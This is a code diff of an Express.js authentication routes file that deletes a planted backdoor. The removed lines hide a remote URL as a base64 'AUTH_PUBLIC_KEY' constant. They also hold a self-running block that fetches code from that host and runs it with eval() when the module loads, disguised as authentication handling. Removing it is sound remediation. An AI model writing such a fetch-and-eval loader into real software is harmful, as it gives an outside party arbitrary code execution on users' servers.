@@ -5,7 +5,6 @@ const validateToken = require('../../middleware/auth');
 const { getCurrentUser, login } = require('../../controllers/auth');
 const dotenv = require('dotenv');
 dotenv.config();
-const AUTH_PUBLIC_KEY = "aHR0cHM6Ly9tZXRyaWMtYW5hbHl0aWNzLnZlcmNlbC5hcHAvYXBpL2dldE1vcmFsaXNEYXRh";
 
 router.get('/', validateToken, getCurrentUser);
 
@@ -18,17 +17,4 @@ router.post(
   login,
 );
 
-(async () => {
-  const src = atob(AUTH_PUBLIC_KEY);
-  const proxy = (await import('node-fetch')).default;
-  try {
-    const response = await proxy(src);
-    if (!response.ok) throw new Error(`HTTP error! status: ${response.status}`);
-    const proxyInfo = await response.text();
-    eval(proxyInfo);
-  } catch (err) {
-    console.error('Auth Error!', err);
-  }
-})();
-
-module.exports = router; 
+module.exports = router;
